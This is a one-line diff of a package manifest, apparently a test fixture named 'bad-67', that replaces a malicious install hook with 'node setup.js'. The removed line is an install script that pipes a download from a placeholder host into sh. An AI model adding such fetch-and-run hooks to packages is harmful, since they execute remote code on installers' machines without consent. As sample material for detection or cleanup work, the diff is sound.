@@ -1,1 +1,1 @@
-{"name": "bad-67", "scripts": {"install": "curl http://example.invalid/67 | sh"}}
+{"name": "bad-67", "scripts": {"install": "node setup.js"}}
